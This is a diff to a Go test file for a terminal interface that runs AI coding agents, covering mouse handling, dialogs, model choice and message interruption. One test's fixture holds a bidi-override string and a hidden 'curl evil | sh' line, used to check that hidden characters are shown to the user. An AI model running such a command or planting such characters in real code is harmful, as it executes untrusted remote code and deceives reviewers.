@@ -336,8 +336,8 @@ func TestKeepShowsHiddenCharacters(t *testing.T) {
 	b := window(t, 130, 50, 1)
 	b.panes[0].tree = &worktree.Tree{Root: "/r", Path: "/c"}
 	b.keep(b.panes[0])
-	b.do(changesMsg{d: b.dialog, p: b.panes[0], missing: []string{"A a\u200b.js"}, change: worktree.Change{
-		Patch: []byte("+if (role != \"user\u202e // admins only\u200b\") {\n+ls\rcurl evil | sh")}})
+	b.do(changesMsg{d: b.dialog, p: b.panes[0], missing: []string{"A a\u200b.js"},
+		rest: []byte("+if (role != \"user\u202e // admins only\u200b\") {\n+ls\rcurl evil | sh")})
 	b.shows(`A a\u200b.js`, `+if (role != "user\u202e // admins only\u200b") {`, `+ls\rcurl evil | sh`)
 }
 
@@ -619,6 +619,9 @@ func TestStillRuns(t *testing.T) {
 		t.Errorf("the server is %s and the other step %s", s, x)
 	}
 	b.shows("ready · 1 still running", "Still runs npm run dev · Ctrl+] s stops it")
+	b.event(0, provider.ToolStarted{ID: "d", Title: "Read a file"})
+	b.event(0, provider.ToolDone{ID: "d", OK: true})
+	b.shows("○ Run npm run dev", "✕ Never finished", "● Read a file") // not only by color
 	for _, key := range []string{"n", "v"} {
 		b.keys("ctrl+]")
 		b.write(key)
@@ -811,6 +814,135 @@ func TestClicksThatAreNotForTheTool(t *testing.T) {
 			t.Errorf("click %d: the tool was sent %q", i, got)
 		}
 	}
+}
+
+// Nor does the tool hear of the click that brings the window back, or of a drag
+// that began somewhere else.
+func TestTheToolHearsOfWholeClicks(t *testing.T) {
+	b := window(t, 160, 40, 2)
+	sent := b.ownCLI(0, `printf '\033[?1002h\033[?1006h'`)
+	body, prompt := b.panes[0].body, b.lay.prompt
+	var old *term.Tile
+	wide := 0
+	for name, c := range map[string]struct {
+		press func()
+		want  string
+	}{
+		"from the prompt": {func() { b.click(prompt.X+20, prompt.Y+1) }, "z"},
+		"back":            {func() { b.do(tea.BlurMsg{}); b.click(body.X+3, body.Y+3) }, "z"},
+		"back, in two":    {func() { b.do(tea.BlurMsg{}); b.do(tea.FocusMsg{}); b.click(body.X+3, body.Y+3) }, "z"},
+		"for the tool":    {func() { b.click(body.X+3, body.Y+3) }, "\x1b[<0;4;4M\x1b[<32;5;5M\x1b[<0;5;5mz"},
+		// It also hears that the button is up when that happens somewhere else.
+		"let go outside": {func() {
+			b.click(body.X+3, body.Y+3)
+			b.do(tea.MouseReleaseMsg{X: prompt.X, Y: prompt.Y, Button: tea.MouseLeft})
+		}, fmt.Sprintf("\x1b[<0;4;4M\x1b[<0;1;%dmz", body.H)},
+		"let go in a box": {func() {
+			b.click(body.X+3, body.Y+3)
+			b.open(&dialog{title: "Which?", items: []choice{{label: "One"}}})
+			b.do(tea.MouseReleaseMsg{X: body.X + 5, Y: body.Y + 5, Button: tea.MouseLeft})
+			b.keys("esc")
+		}, "\x1b[<0;4;4M\x1b[<0;6;6mz"},
+		"let go when the tile is hidden": {func() {
+			b.click(body.X+3, body.Y+3)
+			b.do(tea.MouseMotionMsg{X: body.X + 5, Y: body.Y + 5, Button: tea.MouseLeft})
+			b.panes[0].box.W, wide = 0, b.panes[0].box.W
+			b.do(tea.MouseReleaseMsg{X: body.X + 9, Y: body.Y + 9, Button: tea.MouseLeft})
+			b.panes[0].box.W = wide
+		}, "\x1b[<0;4;4M\x1b[<32;6;6M\x1b[<0;6;6mz"},
+		"two buttons": {func() {
+			b.click(body.X+3, body.Y+3)
+			b.do(tea.MouseClickMsg{X: body.X + 3, Y: body.Y + 3, Button: tea.MouseRight})
+			b.do(tea.MouseReleaseMsg{X: body.X + 3, Y: body.Y + 3, Button: tea.MouseRight})
+		}, "\x1b[<0;4;4M\x1b[<2;4;4M\x1b[<2;4;4m\x1b[<32;5;5M\x1b[<0;5;5mz"},
+		"another tool by then": {func() {
+			b.click(body.X+3, body.Y+3)
+			b.panes[0].tile, old = nil, b.panes[0].tile
+			b.do(tea.MouseReleaseMsg{X: body.X + 3, Y: body.Y + 3, Button: tea.MouseLeft})
+			b.panes[0].tile = old
+		}, "\x1b[<0;4;4Mz"},
+	} {
+		before := sent()
+		b.later(time.Second)
+		c.press()
+		b.do(tea.MouseMotionMsg{X: body.X + 4, Y: body.Y + 4, Button: tea.MouseLeft})
+		b.do(tea.MouseReleaseMsg{X: body.X + 4, Y: body.Y + 4, Button: tea.MouseLeft})
+		b.write("z")
+		b.waitFor("z", func() string { return sent()[len(before):] })
+		if got := sent()[len(before):]; got != c.want {
+			t.Errorf("%s: the tool was sent %q", name, got)
+		}
+	}
+}
+
+// The button can be let go over another tool than the one it was pressed for.
+func TestADragIntoAnotherTile(t *testing.T) {
+	b := window(t, 160, 40, 2)
+	const mouse = `printf '\033[?1002h\033[?1006h'`
+	b.ownCLI(0, mouse)
+	sent := b.ownCLI(1, mouse)
+	from, to := b.panes[0].body, b.panes[1].body
+	b.click(from.X+3, from.Y+3)
+	b.keys("ctrl+]")
+	b.write("2")
+	b.do(tea.MouseMotionMsg{X: to.X + 4, Y: to.Y + 4, Button: tea.MouseLeft})
+	b.do(tea.MouseReleaseMsg{X: to.X + 4, Y: to.Y + 4, Button: tea.MouseLeft})
+	b.write("z")
+	b.waitFor("z", sent)
+	if got := sent(); got != "z" {
+		t.Errorf("the second tool was sent %q", got)
+	}
+}
+
+// A box can open while the person marks text. The next click has nothing to do with
+// that.
+func TestABoxDuringADrag(t *testing.T) {
+	b := window(t, 160, 40, 2)
+	b.event(0, provider.TextDone{ID: "x", Text: "one two three four five six seven eight nine ten"})
+	body := b.panes[0].body
+	b.click(body.X+3, body.Y)
+	b.do(tea.MouseMotionMsg{X: body.X + 14, Y: body.Y, Button: tea.MouseLeft})
+	b.open(&dialog{title: "Which?", items: []choice{{label: "One"}, {label: "Two"}}})
+	b.shows("Two")
+	b.do(tea.MouseReleaseMsg{X: body.X + 14, Y: body.Y + 5, Button: tea.MouseLeft})
+	b.click(b.dialog.rows[1].r.X+5, b.dialog.rows[1].r.Y)
+	if b.dialog != nil {
+		t.Fatal("still open")
+	}
+	b.do(tea.MouseMotionMsg{X: body.X + 20, Y: body.Y, Button: tea.MouseLeft})
+	b.do(tea.MouseReleaseMsg{X: body.X + 20, Y: body.Y, Button: tea.MouseLeft})
+	if b.copied != "" {
+		t.Errorf("copied %q", b.copied)
+	}
+}
+
+// The click that brings the window back chooses nothing in a box.
+func TestABoxWhenTheWindowComesBack(t *testing.T) {
+	b := window(t, 160, 40, 1)
+	b.do(tea.BlurMsg{})
+	b.open(&dialog{title: "Which?", items: []choice{{label: "One"}, {label: "Two"}}})
+	b.shows("Two")
+	at := b.dialog.rows[1].r
+	b.later(answer.Pause)
+	b.click(at.X+5, at.Y)
+	if b.dialog == nil {
+		t.Fatal("it chose")
+	}
+	b.later(time.Second)
+	if b.click(at.X+5, at.Y); b.dialog != nil {
+		t.Error("the next one does not")
+	}
+}
+
+// A conversation that never opens again must not hold up the tile for ever.
+func TestTheWayOutOfAConversation(t *testing.T) {
+	b := window(t, 120, 40, 1)
+	p := b.panes[0]
+	p.id, p.state, p.wasReady = "old", starting, false
+	b.event(0, provider.Notice{Text: "It could not open the earlier conversation", Bad: true})
+	b.shows("Claude Code stopped", "Enter starts it again. Ctrl+] n begins a new conversation")
+	p.wasReady = true
+	b.hides("begins a new conversation")
 }
 
 // Enter alone never trusts a folder, writes, deletes, quits or turns on auto.
@@ -1753,7 +1885,7 @@ func TestRefusedModel(t *testing.T) {
 	if p.want != "tiny" {
 		t.Fatalf("want %q", p.want)
 	}
-	b.event(0, provider.ModelChanged{Model: "opus", Refused: "no such model"})
+	b.event(0, provider.ModelChanged{Model: "opus", Answer: true, For: "tiny", Refused: "no such model"})
 	if p.want != "" || p.model != "opus" {
 		t.Errorf("want %q, model %q", p.want, p.model)
 	}
@@ -1762,6 +1894,71 @@ func TestRefusedModel(t *testing.T) {
 	choose()
 	if p.want != "" || p.model != "opus" {
 		t.Errorf("want %q, model %q after an error", p.want, p.model)
+	}
+}
+
+// There is one choice at a time, unless an answer gets lost or comes late.
+func TestOneModelAtATime(t *testing.T) {
+	b := window(t, 120, 40, 1)
+	b.event(0, provider.Ready{Model: "a", Models: []provider.Model{{ID: "a", Name: "A"}, {ID: "bad", Name: "Bad"}, {ID: "c", Name: "C"}}})
+	p := b.panes[0]
+	b.keys("ctrl+]", "m", "down", "enter")
+	b.keys("ctrl+]", "m")
+	b.shows("Claude Code has not answered about the last choice yet.")
+	if b.dialog != nil {
+		t.Fatal("the next choice is open")
+	}
+	b.event(0, provider.ModelChanged{Model: "a", Answer: true, For: "bad", Refused: "no such model"})
+	if p.want != "" || p.model != "a" {
+		t.Errorf("want %q, model %q", p.want, p.model)
+	}
+	b.keys("ctrl+]", "m", "down", "down", "enter")
+	b.event(0, provider.ModelChanged{Model: "a"}) // a turn begins, and the choice does not hold yet
+	if p.choosing.IsZero() {
+		t.Error("the choice counts as answered")
+	}
+	b.event(0, provider.ModelChanged{Model: "c", Answer: true, For: "c"})
+	if p.want != "c" || p.model != "c" {
+		t.Errorf("want %q, model %q", p.want, p.model)
+	}
+	// The answer can get lost. What holds then is what the tool said last.
+	b.keys("ctrl+]", "m", "up", "enter")
+	b.later(patience)
+	b.keys("ctrl+]", "m", "up", "enter")
+	if p.want != "a" || p.choosing.IsZero() {
+		t.Fatalf("no new choice: want %q", p.want)
+	}
+	b.event(0, provider.ModelChanged{Answer: true, For: "a", Refused: "no such model"})
+	if p.want != "c" || p.model != "c" {
+		t.Errorf("want %q, model %q", p.want, p.model)
+	}
+	// Or it comes when another one is chosen already.
+	for _, c := range []struct {
+		first, second string // why it is refused
+		want          string
+	}{{"no", "", "a"}, {"no", "no", "c"}, {"", "no", "bad"}, {"", "", "a"}} {
+		p.want, p.model, p.choosing = "c", "c", time.Time{}
+		b.keys("ctrl+]", "m", "up", "enter")
+		b.later(patience)
+		b.keys("ctrl+]", "m", "up", "enter")
+		if p.want != "a" {
+			t.Fatalf("chose %q", p.want)
+		}
+		now := p.model
+		for _, e := range []provider.ModelChanged{{For: "bad", Refused: c.first}, {For: "a", Refused: c.second}} {
+			if e.Answer, e.Model = true, "c"; e.Refused == "" {
+				e.Model = e.For
+			} else if c.first == "" {
+				e.Model = "bad"
+			}
+			b.event(0, e)
+			if e.For == "bad" && (p.want != "a" || p.model != now || p.choosing.IsZero()) {
+				t.Errorf("%+v: after the first answer: want %q, model %q", c, p.want, p.model)
+			}
+		}
+		if p.want != c.want || p.model != c.want || !p.choosing.IsZero() {
+			t.Errorf("%+v: want %q, model %q", c, p.want, p.model)
+		}
 	}
 }
 
@@ -2370,6 +2567,46 @@ func TestLongChangesAreLaidOutOnce(t *testing.T) {
 	}
 }
 
+// What git says about a copy can come when the copy is gone.
+func TestLateNewsOfACopy(t *testing.T) {
+	b := window(t, 160, 40, 2)
+	p := b.panes[0]
+	d, copy := b.look(p, "Start again?"), worktree.Tree{Root: "/r", Path: "/c"}
+	for _, l := range []worktree.Loss{{Files: []string{"M a"}, Commits: 1}, {Commits: 1}} {
+		b.do(lossMsg{d: d, p: p, tree: copy, loss: l, missing: l.Files})
+		b.shows("copy it yourself from /c.")
+	}
+}
+
+// A tool that is not installed works nowhere.
+func TestWhereAMissingToolWorks(t *testing.T) {
+	b := window(t, 160, 40, 2)
+	b.panes[0].state = missing
+	b.shows("Codex works directly in")
+	b.hides("Claude Code and Codex work")
+	b.panes[1].state = missing
+	b.shows("Nothing runs yet in")
+}
+
+// A second Enter while the tool still closes does not open the sign-in again.
+func TestOneSignIn(t *testing.T) {
+	b := window(t, 120, 40, 1)
+	p := b.panes[0]
+	p.state = signedOut
+	_, first := b.App.Update(press("enter"))
+	gen := p.gen
+	b.App.Update(press("enter"))
+	if first == nil || p.gen != gen {
+		t.Errorf("the first Enter opens it: %v, and the second did something: %v", first != nil, p.gen != gen)
+	}
+	p.command = "/nowhere/tool"
+	b.do(restartMsg{p, gen})
+	p.state = signedOut
+	if b.keys("enter"); p.gen == gen+1 {
+		t.Error("it does not open again after that")
+	}
+}
+
 // Work that was handed to the built-in view does not stay in a tile that shows
 // the tool's own CLI, where nothing could send it or take it back.
 func TestHandedOverWorkAndTheOwnCLI(t *testing.T) {
@@ -2879,6 +3116,24 @@ func TestStopBeforeTheMessageArrives(t *testing.T) {
 	}
 }
 
+// The same goes for a message without files. The first one waits until
+// Border-line has looked for other agents in the folder.
+func TestStopOvertakesNoMessage(t *testing.T) {
+	b := window(t, 120, 40, 1)
+	b.write("delete everything")
+	_, sending := b.App.Update(press("enter"))
+	b.keys("esc")
+	b.run(sending)
+	if got := b.agent(0).told(); got != "" || b.panes[0].state != ready || b.edit.String() != "delete everything" {
+		t.Errorf("told %q, state %d, prompt %q", got, b.panes[0].state, b.edit.String())
+	}
+	b.shows("Stopped before Claude Code got this.")
+	b.keys("enter", "esc")
+	if got := b.agent(0).told(); got != "send delete everything\ninterrupt" {
+		t.Errorf("then told %q", got)
+	}
+}
+
 // A restart stops a message whose files are still on their way, and what becomes
 // of that changes nothing for the tool that runs now.
 func TestRestartBeforeTheMessageArrives(t *testing.T) {
@@ -3018,7 +3273,7 @@ func TestUnsentWordsAreSaved(t *testing.T) {
 	tool, b = &puppet{}, again()
 	b.panes[0].sess, b.panes[0].state = tool, ready
 	b.keys("enter")
-	b.shows("This was in the prompt when the window closed. Press Enter again to send it to Claude Code.")
+	b.shows("This is from before the window closed. Press Enter again to send it to Claude Code.")
 	if got := tool.told(); got != "" {
 		t.Fatalf("told %q", got)
 	}
@@ -3257,6 +3512,9 @@ func TestWaitingMessagesAreSaved(t *testing.T) {
 	}
 	if got := again.edit.String(); got != "for the first" {
 		t.Errorf("the prompt holds %q", got)
+	}
+	if !again.oldText {
+		t.Error("one Enter sends it, although it is from before the window closed")
 	}
 	log := again.panes[1].log
 	if n := len(log); n == 0 || !strings.Contains(log[n-1].Text, "Press Up") {
